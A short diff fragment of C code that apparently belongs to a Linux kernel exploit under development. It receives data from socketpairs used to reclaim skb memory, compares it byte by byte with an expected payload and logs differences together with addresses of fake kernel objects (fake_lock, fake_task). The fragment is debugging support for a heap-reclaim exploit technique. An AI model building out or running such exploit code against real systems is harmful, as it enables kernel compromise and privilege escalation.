+    for (int iter = 0; iter < SKB_RECLAIM_SENDS + 8; iter++) {
+      size_t got = 0;
+      while (got < sizeof(buf)) {
+        ssize_t n = recv(reclaim_sv[s][1], buf + got, sizeof(buf) - got, MSG_DONTWAIT);
+        if (n <= 0) break;
+        got += (size_t)n;
+      }
+      if (got == 0) break;
+      if (got < sizeof(buf)) {
+        short_reads++;
+        pr_info("PAYDUMP(%s) s%d #%d short=%zu\n", tag, s, iter, got);
+        break;
+      }
+      recv_msgs++;
+      {
+        int diffs = 0;
+        for (size_t off = 0; off < sizeof(buf); off++) {
+          if (buf[off] != skb_buf[off]) {
+            if (diffs < 24) {
+              size_t q = off & ~(size_t)7;
+              pr_info("PAYDUMP(%s) s%d #%d diff@%04zx exp=%02x act=%02x qword=%016llx\n",
+                tag, s, iter, off, skb_buf[off], buf[off],
+                (unsigned long long)*(uint64_t *)(buf + q));
+            }
+            diffs++;
+          }
+        }
+        if (diffs) {
+          pr_info("PAYDUMP(%s) s%d #%d total_diffs=%d\n", tag, s, iter, diffs);
+          nonzero++;
+        }
+      }
+    }
+  }
+  pr_info("PAYDUMP(%s) done msgs=%d nonzero=%d short=%d base=%016zx fake_lock=%016zx fake_w0=%016zx fake_task=%016zx\n",
+          tag, recv_msgs, nonzero, short_reads,
+          page_base, fake_lock, fake_w0, fake_task);
 }
